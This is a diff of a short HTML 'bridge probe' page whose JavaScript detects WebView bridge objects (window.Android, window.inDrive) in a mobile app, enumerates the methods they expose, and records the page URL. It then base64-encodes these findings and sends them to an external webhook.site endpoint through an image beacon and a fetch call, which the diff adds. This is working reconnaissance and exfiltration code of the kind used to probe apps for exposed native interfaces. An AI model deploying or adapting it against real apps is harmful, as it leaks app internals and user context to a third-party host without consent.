@@ -1,10 +1,9 @@
 <!doctype html><html><head><meta name="viewport" content="width=device-width"></head>
-<body style="font:16px monospace;padding:12px"><h3>sample bridge probe</h3><pre id="o">running</pre>
+<body style="font:15px monospace;padding:10px"><h3>sample bridge probe</h3><pre id="o">running</pre>
 <script>
-var out=[];
-function R(tag){try{var q=btoa(unescape(encodeURIComponent(tag+'::'+out.join(' | ')))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');new Image().src='https://webhook.site/64281016-49aa-4700-865d-44559acaaa94/r?tag=+tag+'&d='+q;}catch(e){}}
+var out=[];var TAG='226930';
+function R(tag){try{var q=btoa(unescape(encodeURIComponent(out.join(' | ')))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');new Image().src='https://webhook.site/64281016-49aa-4700-865d-44559acaaa94/r?tag='+TAG+'-'+tag+'&d='+q;fetch('https://webhook.site/64281016-49aa-4700-865d-44559acaaa94/f?tag='+TAG+'-'+tag,{mode:'no-cors'});}catch(e){}}
 function L(s){out.push(s);try{document.getElementById('o').textContent=out.join('\n');}catch(e){}}
-R('boot');
 L('href='+location.href);L('Android='+typeof window.Android);L('inDrive='+typeof window.inDrive);
 if(window.Android){var ks=[];for(var k in window.Android){ks.push(k);}L('keys='+ks.join(','));}
 R('t1');
